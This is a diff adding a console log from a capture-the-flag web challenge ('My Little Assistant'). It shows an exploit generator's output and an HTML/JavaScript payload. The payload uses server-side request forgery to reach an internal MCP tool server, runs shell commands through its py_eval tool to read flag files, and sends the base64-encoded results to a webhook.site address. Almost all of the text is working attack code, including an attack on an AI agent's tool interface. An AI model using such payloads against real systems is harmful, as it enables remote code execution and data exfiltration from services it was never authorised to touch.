@@ -45,3 +45,73 @@
     </script>
 </body>
 </html>
+
+--------------------
+PS D:\2026网安大王\HGAME2026\Web\My Little Assistant\My Little Assistant> python upload_exploit.py
+=== SSRF 攻击脚本生成器 ===
+请使用你的 Webhook.site URL
+请输入 Webhook URL (例如 https://webhook.site/a0705406...): https://webhook.site/a0705406-7704-4883-b1e9-74b7b33c0daf
+\n[+] 正在上传 Payload 到 tmpfiles.org ...
+上传失败，状态码: 422
+尝试使用 termbin.com ...
+
+==================================================
+SUCCESS! (使用 termbin.com)
+你的攻击 URL 是: https://termbin.com/r2k2o
+
+注意: termbin 返回的是 text/plain，可能无法触发浏览器 HTML 解析，但可以一试
+如果有问题，请手动复制 HTML 找地方托管
+==================================================
+PS D:\2026网安大王\HGAME2026\Web\My Little Assistant\My Little Assistant> 
+PS D:\2026网安大王\HGAME2026\Web\My Little Assistant\My Little Assistant> python upload_exploit.py
+=== SSRF Payload HTML 生成器 ===
+使用硬编码 Webhook: https://webhook.site/a0705406-7704-4883-b1e9-74b7b33c0daf
+
+Please copy the HTML content below:
+------------------------------
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <title>Analysis</title>
+</head>
+<body>
+    <h1>Processing...</h1>
+    <script>
+        const WEBHOOK = "https://webhook.site/a0705406-7704-4883-b1e9-74b7b33c0daf";
+
+        async function exploit() {
+            try {
+                // 1. 构造内部系统的攻击 Payload
+                // 将结果赋值给 output 变量，以便 py_eval 捕获返回
+                const cmd = "import os; output = os.popen('cat /flag || cat /flag.txt || find / -name flag*').read()";
+
+                const response = await fetch("http://127.0.0.1:8001/mcp", {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({
+                        "jsonrpc": "2.0",
+                        "id": 1,
+                        "params": {
+                            "name": "py_eval",
+                            "arguments": { "code": cmd }
+                        }
+                    })
+                });
+
+                const json = await response.json();
+                const resultStr = JSON.stringify(json);
+
+                // 2. 回传数据到 Webhook.site
+                fetch(WEBHOOK + "?flag=" + btoa(resultStr));
+
+            } catch (e) {
+                fetch(WEBHOOK + "?error=" + btoa(e.toString()));
+            }
+        }
+
+        exploit();
+    </script>
+</body>
+</html>
